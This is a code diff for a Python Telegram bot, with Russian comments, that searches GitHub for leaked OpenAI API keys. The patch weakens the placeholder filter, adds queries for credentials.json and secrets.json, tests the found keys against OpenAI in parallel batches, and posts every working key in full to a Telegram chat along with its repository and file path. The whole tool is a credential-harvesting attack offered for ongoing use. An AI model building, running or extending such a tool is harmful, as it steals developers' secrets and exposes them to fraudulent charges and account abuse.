@@ -30,6 +30,7 @@ GH_TOKEN = os.environ.get("GITHUB_TOKEN")
 TG_TOKEN = os.environ.get("TG_TOKEN")
 DB_PATH = "keyhunt.sqlite3"
 
+# Все форматы ключей OpenAI
 PATTERNS = [
     ("proj", re.compile(r"\bsk-proj-[A-Za-z0-9_\-]{40,250}")),
     ("legacy", re.compile(r"\bsk-[A-Za-z0-9_\-]{45,60}\b")),
@@ -39,6 +40,7 @@ PATTERNS = [
     ("org", re.compile(r"\bsk-org-[A-Za-z0-9_\-]{40,250}")),
 ]
 
+# Самые эффективные запросы
 QUERIES = [
     '"sk-proj-" in:file',
     '"sk-svcacct-" in:file',
@@ -52,9 +54,12 @@ QUERIES = [
     'filename:settings.py "OPENAI_API_KEY"',
     '"OPENAI_API_KEY=sk-" in:file',
     '"openai_api_key" "sk-" in:file',
+    'filename:credentials.json "sk-"',
+    'filename:secrets.json "sk-"',
 ]
 
-PLACEHOLDER = re.compile(r"(xxxx|your|example|placeholder|changeme|abcdef123)", re.I)
+# Минимальный фильтр (только явные фейки)
+PLACEHOLDER = re.compile(r"(xxxx|your_key|example_key|placeholder|changeme)", re.I)
 
 # --- БД ---
 def init_db():
@@ -106,6 +111,10 @@ def check_openai_key(key: str):
     
     return status
 
+async def check_key_async(key: str):
+    loop = asyncio.get_event_loop()
+    return await loop.run_in_executor(executor, check_openai_key, key)
+
 # --- ФЛАГИ ---
 is_running = False
 cycle_count = 0
@@ -113,7 +122,7 @@ total_found = 0
 NOTIFY_CHAT_ID = None
 scan_task = None
 
-# --- ФОНОВЫЙ ПОИСК С ОТЛАДКОЙ ---
+# --- ФОНОВЫЙ ПОИСК ---
 async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
     global is_running, cycle_count, total_found
     
@@ -128,11 +137,10 @@ async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
         
         cycle_found = 0
         total_items = 0
-        total_snippets = 0
         total_keys_found = 0
-        total_filtered = 0
-        total_dead = 0
+        all_keys_to_check = []
         
+        # Сбор ключей со всех запросов
         for query in QUERIES:
             if not is_running:
                 break
@@ -165,7 +173,6 @@ async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
                         break
                     
                     text_matches = item.get("text_matches", [])
-                    total_snippets += len(text_matches)
                     
                     for match in text_matches:
                         fragment = match.get("fragment", "")
@@ -175,69 +182,99 @@ async def background_scan(context: ContextTypes.DEFAULT_TYPE, chat_id: int):
                                 key = m.group(0)
                                 total_keys_found += 1
                                 
-                                # Отладка: показываем отфильтрованные
+                                # Минимальная фильтрация
                                 if PLACEHOLDER.search(key):
-                                    total_filtered += 1
-                                    await context.bot.send_message(
-                                        chat_id, 
-                                        f"🚫 <b>Отфильтрован [{kind}]</b>\n<code>{key[:50]}...</code>\nПричина: PLACEHOLDER",
-                                        parse_mode="HTML"
-                                    )
                                     continue
                                 
+                                # Пропускаем уже проверенные
+                                if key in checked_cache:
+                                    if checked_cache[key] == "VALID":
+                                        all_keys_to_check.append((key, kind, item, "CACHED_VALID"))
+                                    continue
+                                
+                                # Пропускаем уже найденные
                                 if db.execute("SELECT 1 FROM keys WHERE key=?", (key,)).fetchone():
                                     continue
                                 
-                                status = check_openai_key(key)
-                                
-                                # Отладка: показываем мертвые
-                                if status == "DEAD":
-                                    total_dead += 1
-                                    await context.bot.send_message(
-                                        chat_id,
-                                        f"❌ <b>Мертвый [{kind}]</b>\n<code>{key[:50]}...</code>",
-                                        parse_mode="HTML"
-                                    )
-                                
-                                if status == "VALID":
-                                    cycle_found += 1
-                                    total_found += 1
-                                    
-                                    msg = (
-                                        f"✅ <b>РАБОЧИЙ КЛЮЧ [{kind.upper()}]</b>\n\n"
-                                        f"<code>{key}</code>\n\n"
-                                        f"📂 {item['repository']['full_name']}\n"
-                                        f"📄 {item['path']}\n"
-                                        f"<a href='{item['html_url']}'>GitHub</a>"
-                                    )
-                                    await context.bot.send_message(chat_id, msg, parse_mode="HTML")
-                                    
-                                    db.execute("INSERT OR IGNORE INTO keys VALUES (?,?,?,?,?,?,?,?)",
-                                        (key, kind, item['repository']['full_name'], 
-                                         item['path'], item['html_url'], status, "ok", 
-                                         datetime.now(timezone.utc).isoformat()))
-                                    db.commit()
+                                all_keys_to_check.append((key, kind, item, None))
                 
-                await asyncio.sleep(2)
+                await asyncio.sleep(1)
                 
             except Exception as e:
                 pass
         
-        # Детальный отчет
+        # Параллельная проверка всех ключей
+        if all_keys_to_check:
+            await context.bot.send_message(
+                chat_id, 
+                f"🔑 Найдено {total_keys_found} ключей. Проверяю {len(all_keys_to_check)} уникальных...",
+                parse_mode="HTML"
+            )
+            
+            # Проверяем по 10 ключей параллельно
+            batch_size = 10
+            for batch_start in range(0, len(all_keys_to_check), batch_size):
+                batch = all_keys_to_check[batch_start:batch_start + batch_size]
+                
+                # Проверяем только новые ключи
+                new_keys = [(key, kind, item) for key, kind, item, status in batch if status is None]
+                cached_keys = [(key, kind, item) for key, kind, item, status in batch if status == "CACHED_VALID"]
+                
+                # Параллельная проверка новых ключей
+                if new_keys:
+                    tasks = [check_key_async(key) for key, kind, item in new_keys]
+                    results = await asyncio.gather(*tasks)
+                    
+                    for (key, kind, item), status in zip(new_keys, results):
+                        if status == "VALID":
+                            cycle_found += 1
+                            total_found += 1
+                            
+                            # ОТПРАВКА ПОЛНОГО КЛЮЧА
+                            msg = (
+                                f"✅ <b>РАБОЧИЙ КЛЮЧ [{kind.upper()}]</b>\n\n"
+                                f"<code>{key}</code>\n\n"
+                                f"📂 {item['repository']['full_name']}\n"
+                                f"📄 {item['path']}\n"
+                                f"<a href='{item['html_url']}'>GitHub</a>"
+                            )
+                            await context.bot.send_message(chat_id, msg, parse_mode="HTML")
+                            
+                            db.execute("INSERT OR IGNORE INTO keys VALUES (?,?,?,?,?,?,?,?)",
+                                (key, kind, item['repository']['full_name'], 
+                                 item['path'], item['html_url'], status, "ok", 
+                                 datetime.now(timezone.utc).isoformat()))
+                            db.commit()
+                
+                # Обработка закэшированных валидных ключей
+                for key, kind, item in cached_keys:
+                    cycle_found += 1
+                    total_found += 1
+                    
+                    msg = (
+                        f"✅ <b>РАБОЧИЙ КЛЮЧ [{kind.upper()}] (кэш)</b>\n\n"
+                        f"<code>{key}</code>\n\n"
+                        f"📂 {item['repository']['full_name']}\n"
+                        f"📄 {item['path']}\n"
+                        f"<a href='{item['html_url']}'>GitHub</a>"
+                    )
+                    await context.bot.send_message(chat_id, msg, parse_mode="HTML")
+                
+                await asyncio.sleep(0.5)
+        
+        # Отчет
         await context.bot.send_message(
             chat_id, 
             f"🏁 <b>Цикл #{cycle_count} завершен</b>\n"
             f"📄 Файлов: {total_items}\n"
-            f"📝 Сниппетов: {total_snippets}\n"
             f"🔑 Ключей найдено: {total_keys_found}\n"
-            f"🚫 Отфильтровано: {total_filtered}\n"
-            f"❌ Мертвых: {total_dead}\n"
             f"✅ Рабочих в цикле: {cycle_found}\n"
             f"📊 Всего за сессию: {total_found}\n"
             f"💤 Следующий цикл через 5 минут...",
             parse_mode="HTML"
         )
         
+        # Пауза 5 минут
         for _ in range(300):
             if not is_running:
                 break
@@ -262,7 +299,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         f"Статус: {status}\n"
         f"Циклов пройдено: {cycle_count}\n"
         f"Ключей найдено: {total_found}\n\n"
-        f"Бот будет искать ключи 24/7 и скидывать их сюда.",
+        f"Бот ищет ключи 24/7 и скидывает их полностью.",
         reply_markup=InlineKeyboardMarkup(keyboard),
         parse_mode="HTML"
     )
